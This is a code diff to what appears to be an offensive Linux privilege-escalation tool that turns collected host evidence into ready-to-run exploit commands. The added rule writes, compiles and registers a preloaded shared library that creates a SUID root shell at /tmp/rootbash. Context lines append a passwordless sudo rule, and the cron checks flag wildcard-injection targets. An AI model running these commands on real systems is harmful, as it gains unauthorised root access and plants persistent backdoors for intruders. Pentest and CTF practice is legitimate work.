@@ -238,6 +238,16 @@ def rule_writable(ev: dict) -> list[Finding]:
                 severity="critical", confidence="firm",
                 summary="Add a NOPASSWD rule for your user.",
                 commands=[f"echo '$(whoami) ALL=(ALL) NOPASSWD: ALL' >> {p}", "sudo /bin/bash"]))
+        elif p == "/etc/ld.so.preload" or p.startswith("/etc/ld.so.conf"):
+            out.append(Finding(
+                id="writable-ld-preload", title=f"writable {p} -> root via preloaded library",
+                severity="critical", confidence="firm",
+                summary=f"You can edit {p}; a library you list there loads into every dynamically-linked "
+                        "program root runs (cron, su, login), giving code execution as root.",
+                commands=["cat > /tmp/x.c <<'EOF'\n#include <stdlib.h>\n#include <unistd.h>\n"
+                          "void _init(){setuid(0);system(\"cp /bin/bash /tmp/rootbash;chmod 4755 /tmp/rootbash\");}\nEOF",
+                          "gcc -fPIC -shared -nostartfiles -o /tmp/x.so /tmp/x.c",
+                          "echo /tmp/x.so >> /etc/ld.so.preload", "# wait for a root process, then: /tmp/rootbash -p"]))
         elif "/systemd/" in p or p.endswith((".service", ".timer")):
             out.append(Finding(
                 id=f"writable-unit-{_basename(p)}", title=f"writable systemd unit {p} -> root",
@@ -261,9 +271,14 @@ def rule_writable(ev: dict) -> list[Finding]:
     return out
 
 
+def _scheduled_lines(ev: dict) -> list[str]:
+    """Commands that run as root on a schedule: crontab entries + pspy UID=0 lines."""
+    return (ev.get("crontab", []) or []) + (ev.get("pspy", []) or [])
+
+
 def _cron_script_paths(ev: dict) -> list[str]:
     out = []
-    for line in ev.get("crontab", []) or []:
+    for line in _scheduled_lines(ev):
         for tok in line.split():
             if tok.startswith("/") and ("." in _basename(tok) or "/bin/" not in tok):
                 out.append(tok)
@@ -277,7 +292,7 @@ def _dir_writable(path: str, writable_set: set[str]) -> bool:
 
 def rule_cron(ev: dict) -> list[Finding]:
     out: list[Finding] = []
-    for line in ev.get("crontab", []) or []:
+    for line in _scheduled_lines(ev):
         # wildcard injection (tar/rsync/zip/chown with *)
         if re.search(r"\b(tar|rsync|zip|chown|chmod|7z)\b.*\*", line):
             tool = re.search(r"\b(tar|rsync|zip|chown|chmod|7z)\b", line).group(1)
@@ -455,4 +470,12 @@ def analyze(ev: dict) -> list[Finding]:
     for rule in RULES:
         findings += rule(ev)
     findings.sort(key=lambda f: f.rank)
-    return findings
+    # the same path can be reported by two sources (e.g. a job seen in both
+    # crontab and pspy); keep the highest-ranked instance of each id
+    seen: set[str] = set()
+    unique = []
+    for f in findings:
+        if f.id not in seen:
+            seen.add(f.id)
+            unique.append(f)
+    return unique
